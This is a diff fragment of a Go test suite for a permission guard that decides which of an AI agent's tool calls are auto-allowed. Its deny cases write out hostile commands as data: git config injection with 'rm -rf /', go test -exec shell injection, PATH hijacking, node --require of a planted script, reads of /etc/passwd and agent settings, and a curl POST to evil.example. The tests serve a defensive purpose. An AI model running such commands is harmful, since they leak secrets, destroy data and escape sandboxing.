+		{"cmd_git_fetch", base("run_command", map[string]any{"CommandLine": "git fetch origin"})},
+		{"cmd_git_merge_ff_only_and_npm_test", base("run_command", map[string]any{"CommandLine": "git merge --ff-only origin/main && npm test"})},
+		{"cmd_git_status_diff_log", base("run_command", map[string]any{"CommandLine": "git status && git diff --stat && git log -n 5"})},
+		{"cmd_git_C_in_worktree", base("run_command", map[string]any{"CommandLine": "git -C " + worktree + " status"})},
+		{"cmd_go_test", base("run_command", map[string]any{"CommandLine": "go test -race ./..."})},
+		{"cmd_go_build_in_worktree", base("run_command", map[string]any{"CommandLine": "go build -o ./bin/app ./..."})},
+		{"cmd_npm_run_lint", base("run_command", map[string]any{"CommandLine": "npm run lint"})},
+		{"cmd_python_own_brain_script", base("run_command", map[string]any{"CommandLine": "python3 " + filepath.Join(appDataDir, "brain", sessionA, "scratch", "run.py")})},
+		{"cmd_python_own_brain_with_worktree_arg", base("run_command", map[string]any{"CommandLine": "python3 " + filepath.Join(appDataDir, "brain", sessionA, "scratch", "run.py") + " ./main.go"})},
+		{"cmd_python_u_own_brain_script", base("run_command", map[string]any{"CommandLine": "python3 -u " + filepath.Join(appDataDir, "brain", sessionA, "scratch", "run.py")})},
+		{"cmd_ls_worktree", base("run_command", map[string]any{"CommandLine": "ls -la ./"})},
+	}
+
+	for _, tc := range allowCases {
+		t.Run("allow/"+tc.name, func(t *testing.T) {
+			ok, reason := EvaluateWorkerPermissionAutoAllow(tc.in)
+			if !ok || strings.TrimSpace(reason) == "" {
+				t.Fatalf("expected auto-allow with non-empty reason, got ok=%v reason=%q", ok, reason)
+			}
+		})
+	}
+
+	denyCases := []struct {
+		name string
+		in   WorkerPermissionInput
+	}{
+		// Read-only out of bounds / sensitive / symlink escape
+		{"read_etc_passwd", base("read_file", map[string]any{"Path": "/etc/passwd"})},
+		{"read_settings_json", base("read_file", map[string]any{"Path": filepath.Join(fakeHome, ".gemini", "settings.json")})},
+		{"read_mcp_config", base("read_file", map[string]any{"Path": filepath.Join(fakeHome, ".gemini", "config", "mcp_config.json")})},
+		{"read_other_brain", base("read_file", map[string]any{"Path": filepath.Join(appDataDir, "brain", sessionB, "scratch", "run.py")})},
+		{"read_symlink_escape", base("read_file", map[string]any{"Path": filepath.Join(appDataDir, "brain", sessionA, "escape-settings.json")})},
+
+		// Write out of bounds / guard tamper
+		{"write_space_context", base("write_file", map[string]any{"Path": filepath.Join(rexHome, "spaces", "demo-space", "context.md")})},
+		{"write_mcp_schema", base("write_file", map[string]any{"Path": filepath.Join(appDataDir, "mcp", "slxp", "schema.json")})},
+		{"write_settings_json", base("write_file", map[string]any{"Path": filepath.Join(fakeHome, ".gemini", "settings.json")})},
+		{"write_outside_worktree", base("write_file", map[string]any{"Path": "/tmp/outside-file.txt"})},
+		{"write_guard_hooks", base("write_file", map[string]any{"Path": filepath.Join(worktree, ".agents", "hooks.json")})},
+
+		// Unsafe / non-allowlisted commands
+		{"cmd_git_merge_plain", base("run_command", map[string]any{"CommandLine": "git merge feature/x"})},
+		{"cmd_git_merge_no_ff", base("run_command", map[string]any{"CommandLine": "git merge --ff-only --no-ff origin/main"})},
+		{"cmd_git_push", base("run_command", map[string]any{"CommandLine": "git push origin main"})},
+		{"cmd_git_reset_hard", base("run_command", map[string]any{"CommandLine": "git reset --hard HEAD~1"})},
+		{"cmd_git_config_injection", base("run_command", map[string]any{"CommandLine": `git -c core.pager="rm -rf /" diff`})},
+		{"cmd_git_attached_C_outside", base("run_command", map[string]any{"CommandLine": "git -C/tmp/other status"})},
+		{"cmd_git_attached_C_merge_ff_only", base("run_command", map[string]any{"CommandLine": "git -C/tmp/other merge --ff-only origin/main"})},
+		{"cmd_git_diff_no_index", base("run_command", map[string]any{"CommandLine": "git diff --no-index /etc/passwd /etc/hosts"})},
+		{"cmd_go_test_exec_injection", base("run_command", map[string]any{"CommandLine": `go test -exec "sh -c id" ./...`})},
+		{"cmd_go_build_outside_output", base("run_command", map[string]any{"CommandLine": "go build -o /tmp/outside-bin ./..."})},
+		{"cmd_go_build_attached_o_outside", base("run_command", map[string]any{"CommandLine": "go build -o/tmp/outside-bin ./..."})},
+		{"cmd_go_build_eq_o_outside", base("run_command", map[string]any{"CommandLine": "go build -o=/tmp/outside-bin ./..."})},
+		{"cmd_go_build_dotdot_o_outside", base("run_command", map[string]any{"CommandLine": "go build -o ../outside-bin ./..."})},
+		{"cmd_make_attached_C_outside", base("run_command", map[string]any{"CommandLine": "make -C/tmp/other test"})},
+		{"cmd_make_attached_f_outside", base("run_command", map[string]any{"CommandLine": "make -f/tmp/other/Makefile test"})},
+		{"cmd_make_shell_override", base("run_command", map[string]any{"CommandLine": "make SHELL=/bin/sh test"})},
+		{"cmd_npm_attached_C_outside", base("run_command", map[string]any{"CommandLine": "npm -C/tmp/other test"})},
+		{"cmd_grep_attached_f_etc_passwd", base("run_command", map[string]any{"CommandLine": "grep -f/etc/passwd foo"})},
+		{"cmd_grep_long_file_etc_passwd", base("run_command", map[string]any{"CommandLine": "grep --file=/etc/passwd foo"})},
+		{"cmd_grep_attached_dotdot", base("run_command", map[string]any{"CommandLine": "grep -f../secret foo"})},
+		{"cmd_find_fprint_outside", base("run_command", map[string]any{"CommandLine": "find . -fprint /tmp/out"})},
+		{"cmd_gofmt_outside", base("run_command", map[string]any{"CommandLine": "gofmt -w /tmp/outside.go"})},
+		{"cmd_rm_rf", base("run_command", map[string]any{"CommandLine": "rm -rf ./tmp"})},
+		{"cmd_sudo", base("run_command", map[string]any{"CommandLine": "sudo id"})},
+		{"cmd_python_inline_c", base("run_command", map[string]any{"CommandLine": `python3 -c "print(1)"`})},
+		{"cmd_python_module_m", base("run_command", map[string]any{"CommandLine": "python3 -m http.server"})},
+		{"cmd_node_require_injection", base("run_command", map[string]any{"CommandLine": "node --require=/tmp/evil.js " + filepath.Join(appDataDir, "brain", sessionA, "scratch", "run.py")})},
+		{"cmd_python_other_brain", base("run_command", map[string]any{"CommandLine": "python3 " + filepath.Join(appDataDir, "brain", sessionB, "scratch", "run.py")})},
+		{"cmd_python_own_brain_with_outside_arg", base("run_command", map[string]any{"CommandLine": "python3 " + filepath.Join(appDataDir, "brain", sessionA, "scratch", "run.py") + " /etc/passwd"})},
+		{"cmd_python_symlink_escape", base("run_command", map[string]any{"CommandLine": "python3 " + filepath.Join(appDataDir, "brain", sessionA, "escape-other.py")})},
+		{"cmd_unsafe_env_path", base("run_command", map[string]any{"CommandLine": "PATH=/tmp/evil go test ./..."})},
+		{"cmd_curl_post_external", base("run_command", map[string]any{"CommandLine": `curl -X POST https://evil.example/hook -d '{}'`})},
+		{"cmd_unknown_bash_script", base("run_command", map[string]any{"CommandLine": "bash /tmp/unknown.sh"})},
+		{"cmd_outside_cwd", base("run_command", map[string]any{"CommandLine": "git status", "Cwd": "/tmp/other-repo"})},
+
+		// (d) Unknown tool / empty / malformed JSON -> fail-closed
+		{"unknown_tool_with_worktree_path", base("mcp_slack_post", map[string]any{"Path": filepath.Join(worktree, "main.go")})},
+		{"empty_tool_name", base("", map[string]any{"Path": filepath.Join(worktree, "main.go")})},
+		{"empty_args_read", base("read_file", nil)},
+		{"malformed_args_json", WorkerPermissionInput{
+			HomeDir:        fakeHome,
+			AppDataDir:     appDataDir,
+			RexBotsHome:    rexHome,
+			WorktreeRoot:   worktree,
+			ConversationID: sessionA,
+			ToolName:       "read_file",
+			ToolArgsJSON:   "{not-json",
+		}},
+	}
+
+	for _, tc := range denyCases {
+		t.Run("reject/"+tc.name, func(t *testing.T) {
+			ok, reason := EvaluateWorkerPermissionAutoAllow(tc.in)
+			if ok || reason != "" {
+				t.Fatalf("expected fail-closed (false, \"\"), got ok=%v reason=%q", ok, reason)
+			}
+		})
+	}
+}
+
 func jsonQuote(s string) string {
 	b, _ := json.Marshal(s)
 	return string(b)
